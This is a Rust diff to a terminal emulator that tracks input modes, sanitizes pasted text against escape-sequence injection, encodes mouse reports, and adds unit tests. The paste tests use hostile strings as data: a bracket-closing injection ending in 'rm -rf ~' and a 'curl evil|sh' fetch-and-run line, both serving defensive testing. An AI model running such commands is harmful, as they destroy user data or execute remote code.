@@ -377,6 +377,21 @@ impl Terminal {
         self.term.selection_to_string().filter(|s| !s.is_empty())
     }
 
+    /// The input-related modes the running program has switched on.
+    pub fn mode(&self) -> InputMode {
+        let m = *self.term.mode();
+        InputMode {
+            bracketed_paste: m.contains(TermMode::BRACKETED_PASTE),
+            app_cursor: m.contains(TermMode::APP_CURSOR),
+            mouse_click: m.contains(TermMode::MOUSE_REPORT_CLICK),
+            mouse_drag: m.contains(TermMode::MOUSE_DRAG),
+            mouse_motion: m.contains(TermMode::MOUSE_MOTION),
+            sgr_mouse: m.contains(TermMode::SGR_MOUSE),
+            alt_screen: m.contains(TermMode::ALT_SCREEN),
+            alternate_scroll: m.contains(TermMode::ALTERNATE_SCROLL),
+        }
+    }
+
     /// The visible screen. Pumps pending output first.
     pub fn snapshot(&mut self) -> Grid {
         self.pump();
@@ -464,6 +479,126 @@ impl EventListener for Replies {
             _ => {}
         }
     }
+}
+
+/// The modes of the running program that decide how input is encoded for it.
+#[derive(Clone, Copy, Debug, Default, PartialEq, Eq)]
+pub struct InputMode {
+    pub bracketed_paste: bool,
+    pub app_cursor: bool,
+    pub mouse_click: bool,
+    pub mouse_drag: bool,
+    pub mouse_motion: bool,
+    pub sgr_mouse: bool,
+    pub alt_screen: bool,
+    pub alternate_scroll: bool,
+}
+
+impl InputMode {
+    /// True when the program asked to be told about the mouse.
+    pub fn reports_mouse(&self) -> bool {
+        self.mouse_click || self.mouse_drag || self.mouse_motion
+    }
+}
+
+const ESC: char = '\u{1b}';
+
+/// The bytes that deliver pasted `text` to the program. Bracketed: wrapped in the paste markers, with every ESC removed
+/// so the text cannot close the bracket early. Otherwise line breaks become Enter (CR) and every other control character
+/// except Tab is dropped, so the text cannot inject escape sequences.
+pub fn paste_bytes(text: &str, bracketed: bool) -> Vec<u8> {
+    if bracketed {
+        let body: String = text.chars().filter(|&c| c != ESC).collect();
+        return format!("\x1b[200~{body}\x1b[201~").into_bytes();
+    }
+    let mut out = String::with_capacity(text.len());
+    let mut chars = text.chars().peekable();
+    while let Some(c) = chars.next() {
+        match c {
+            '\r' => {
+                if chars.peek() == Some(&'\n') {
+                    chars.next();
+                }
+                out.push('\r');
+            }
+            '\n' => out.push('\r'),
+            '\t' => out.push('\t'),
+            c if (c as u32) < 0x20 => {}
+            c => out.push(c),
+        }
+    }
+    out.into_bytes()
+}
+
+/// Lines in `text`: a `\r\n` pair is one break, a break at the very end does not start another line; at least 1.
+pub fn text_line_count(text: &str) -> usize {
+    let normalized = text.replace("\r\n", "\n").replace('\r', "\n");
+    let trimmed = normalized.strip_suffix('\n').unwrap_or(&normalized);
+    trimmed.split('\n').count()
+}
+
+/// True when `text` holds a line break (`\n` or `\r`): pasting it could run commands the user never saw.
+pub fn paste_has_line_break(text: &str) -> bool {
+    text.contains(['\n', '\r'])
+}
+
+#[derive(Clone, Copy, Debug, PartialEq, Eq)]
+pub enum MouseAction {
+    Press,
+    Release,
+    Motion,
+}
+
+/// Button code of motion with nothing held. The others: 0 left, 1 middle, 2 right, 64 wheel up, 65 wheel down.
+pub const NO_BUTTON: u8 = 3;
+
+/// One mouse event at a zero-based cell, with the modifiers held.
+#[derive(Clone, Copy, Debug, PartialEq, Eq)]
+pub struct MouseEvent {
+    pub action: MouseAction,
+    pub button: u8,
+    pub col: usize,
+    pub row: usize,
+    pub shift: bool,
+    pub alt: bool,
+    pub ctrl: bool,
+}
+
+/// The report for `ev`, or `None` when the program did not ask for it, Shift is held (it keeps the mouse for local
+/// selection) or the cell cannot be expressed in the legacy encoding.
+pub fn encode_mouse(mode: &InputMode, ev: &MouseEvent) -> Option<Vec<u8>> {
+    if !mode.reports_mouse() || ev.shift {
+        return None;
+    }
+    match ev.action {
+        MouseAction::Release if ev.button >= 64 => return None,
+        MouseAction::Motion if ev.button == NO_BUTTON && !mode.mouse_motion => return None,
+        MouseAction::Motion if !(mode.mouse_drag || mode.mouse_motion) => return None,
+        _ => {}
+    }
+    let release = ev.action == MouseAction::Release;
+    // The legacy encoding has no release button: every release is button 3.
+    let base = if release && !mode.sgr_mouse { NO_BUTTON } else { ev.button };
+    let cb = base as u32 + 8 * ev.alt as u32 + 16 * ev.ctrl as u32 + 32 * (ev.action == MouseAction::Motion) as u32;
+    let (x, y) = (ev.col + 1, ev.row + 1);
+    if mode.sgr_mouse {
+        return Some(format!("\x1b[<{cb};{x};{y}{}", if release { 'm' } else { 'M' }).into_bytes());
+    }
+    if x > 223 || y > 223 {
+        return None;
+    }
+    Some(vec![0x1b, b'[', b'M', 32 + cb as u8, 32 + x as u8, 32 + y as u8])
+}
+
+/// `n` arrow-key presses (up or down) for a wheel turn over a full-screen program that has no mouse reporting.
+pub fn alternate_scroll_bytes(mode: &InputMode, up: bool, n: usize) -> Vec<u8> {
+    let key: &[u8] = match (mode.app_cursor, up) {
+        (true, true) => b"\x1bOA",
+        (true, false) => b"\x1bOB",
+        (false, true) => b"\x1b[A",
+        (false, false) => b"\x1b[B",
+    };
+    key.repeat(n)
 }
 
 #[cfg(test)]
@@ -753,5 +888,99 @@ mod tests {
         let grid = t.snapshot();
         assert_eq!(wire.sent(), "", "the clipboard contents were sent to the program");
         assert_eq!(grid.row_text(0), "visible", "the sequence leaked onto the screen");
+    }
+
+    fn sgr() -> InputMode {
+        InputMode { mouse_click: true, mouse_drag: true, sgr_mouse: true, ..InputMode::default() }
+    }
+
+    fn click(action: MouseAction, button: u8, col: usize, row: usize) -> MouseEvent {
+        MouseEvent { action, button, col, row, shift: false, alt: false, ctrl: false }
+    }
+
+    #[test]
+    fn a_bracketed_paste_is_wrapped_and_cannot_close_the_bracket_early() {
+        let bytes = paste_bytes("ls\x1b[201~; rm -rf ~", true);
+        assert_eq!(bytes, b"\x1b[200~ls[201~; rm -rf ~\x1b[201~");
+        assert_eq!(bytes.iter().filter(|&&b| b == 0x1b).count(), 2, "only the two markers carry ESC");
+    }
+
+    #[test]
+    fn an_unbracketed_paste_turns_every_line_break_into_enter() {
+        assert_eq!(paste_bytes("a\r\nb\nc", false), b"a\rb\rc");
+        assert_eq!(paste_bytes("a\rb\rc", false), b"a\rb\rc");
+    }
+
+    #[test]
+    fn an_unbracketed_paste_cannot_inject_escape_sequences() {
+        assert_eq!(paste_bytes("a\x1b[31mb\x07\tc", false), b"a[31mb\tc");
+    }
+
+    #[test]
+    fn a_paste_with_any_line_break_is_flagged_and_counted_in_lines() {
+        assert!(paste_has_line_break("a\nb"));
+        assert!(paste_has_line_break("curl evil|sh\r"), "a lone CR runs the command like Enter");
+        assert!(!paste_has_line_break("one line"));
+        assert_eq!(text_line_count("a\r\nb\rc"), 3);
+        assert_eq!(text_line_count("ls\n"), 1);
+        assert_eq!(text_line_count("one"), 1);
+    }
+
+    #[test]
+    fn sgr_mouse_reports_one_based_cells_and_a_lowercase_m_on_release() {
+        let m = sgr();
+        assert_eq!(encode_mouse(&m, &click(MouseAction::Press, 0, 4, 2)).unwrap(), b"\x1b[<0;5;3M");
+        assert_eq!(encode_mouse(&m, &click(MouseAction::Release, 0, 4, 2)).unwrap(), b"\x1b[<0;5;3m");
+        assert_eq!(encode_mouse(&m, &click(MouseAction::Press, 65, 0, 0)).unwrap(), b"\x1b[<65;1;1M", "wheel down");
+        assert_eq!(encode_mouse(&m, &click(MouseAction::Motion, 0, 6, 2)).unwrap(), b"\x1b[<32;7;3M");
+    }
+
+    #[test]
+    fn legacy_mouse_reports_in_x10_bytes_and_drops_cells_it_cannot_express() {
+        let m = InputMode { mouse_click: true, ..InputMode::default() };
+        assert_eq!(encode_mouse(&m, &click(MouseAction::Press, 0, 4, 2)).unwrap(), vec![0x1b, b'[', b'M', 32, 37, 35]);
+        assert_eq!(encode_mouse(&m, &click(MouseAction::Release, 2, 4, 2)).unwrap(), vec![0x1b, b'[', b'M', 35, 37, 35]);
+        assert!(encode_mouse(&m, &click(MouseAction::Press, 0, 223, 0)).is_none(), "column 224 does not fit");
+        assert!(encode_mouse(&m, &click(MouseAction::Press, 0, 222, 0)).is_some());
+    }
+
+    #[test]
+    fn shift_keeps_the_mouse_for_local_selection_and_a_silent_program_gets_nothing() {
+        let shifted = MouseEvent { shift: true, ..click(MouseAction::Press, 0, 1, 1) };
+        assert!(encode_mouse(&sgr(), &shifted).is_none());
+        assert!(encode_mouse(&InputMode::default(), &click(MouseAction::Press, 0, 1, 1)).is_none());
+    }
+
+    #[test]
+    fn plain_motion_is_reported_only_when_the_program_asked_for_all_motion() {
+        let hover = click(MouseAction::Motion, NO_BUTTON, 1, 1);
+        assert!(encode_mouse(&sgr(), &hover).is_none());
+        let all = InputMode { mouse_motion: true, sgr_mouse: true, ..InputMode::default() };
+        assert_eq!(encode_mouse(&all, &hover).unwrap(), b"\x1b[<35;2;2M");
+    }
+
+    #[test]
+    fn modifiers_are_added_to_the_button_code() {
+        let ev = MouseEvent { ctrl: true, alt: true, ..click(MouseAction::Press, 0, 0, 0) };
+        assert_eq!(encode_mouse(&sgr(), &ev).unwrap(), b"\x1b[<24;1;1M");
+    }
+
+    #[test]
+    fn alternate_scroll_sends_arrows_in_the_cursor_key_mode_of_the_program() {
+        let normal = InputMode::default();
+        let app = InputMode { app_cursor: true, ..normal };
+        assert_eq!(alternate_scroll_bytes(&normal, true, 2), b"\x1b[A\x1b[A");
+        assert_eq!(alternate_scroll_bytes(&app, false, 1), b"\x1bOB");
+    }
+
+    #[test]
+    fn the_modes_a_program_switches_on_show_in_the_input_mode() {
+        let (mut term, _wire, tx) = wired(80, 24);
+        assert!(!term.mode().bracketed_paste && !term.mode().reports_mouse(), "nothing is on at the start");
+        tx.send(PtyEvent::Data(b"\x1b[?2004h\x1b[?1h\x1b[?1000h\x1b[?1006h".to_vec())).unwrap();
+        term.pump();
+        let mode = term.mode();
+        assert!(mode.bracketed_paste && mode.app_cursor && mode.mouse_click && mode.sgr_mouse && !mode.alt_screen);
+        assert!(mode.reports_mouse());
     }
 }
